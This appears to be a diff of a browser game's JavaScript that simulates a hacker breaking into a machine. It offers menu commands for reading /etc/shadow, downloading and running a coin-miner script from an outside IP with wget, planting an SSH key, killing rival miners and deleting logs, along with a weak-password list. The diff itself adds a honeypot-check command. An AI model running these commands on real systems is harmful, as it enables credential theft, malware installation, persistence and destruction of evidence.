@@ -2,7 +2,7 @@ import { goals, LET_IN_AFTER, Shell } from './engine.js';
 
 const $ = id => document.getElementById(id);
 const PASSWORDS = ['123456', 'admin', 'root', 'password'];
-const COMMANDS = [['See what machine this is', 'uname -a; nproc'], ['Look for files', 'ls; cat notes.txt'], ['Read the secret password file', 'cat /etc/shadow'],
+const COMMANDS = [['Check it isn\'t a trap', 'echo "321" > /tmp/.x; cat /tmp/.x'], ['See what machine this is', 'uname -a; nproc'], ['Look for files', 'ls; cat notes.txt'], ['Read the secret password file', 'cat /etc/shadow'],
   ['Download a coin miner', 'cd /tmp && wget http://192.0.2.1/miner.sh && sh miner.sh'], ['Leave myself a key', 'echo "ssh-rsa AAAA me" >> ~/.ssh/authorized_keys'],
   ['Stop other hackers\' programs', 'pkill -9 xmrig'], ['Wipe my tracks', 'history -c; rm -rf /var/log']];
 let machine, list, shell, tries, commands, wanted, began;
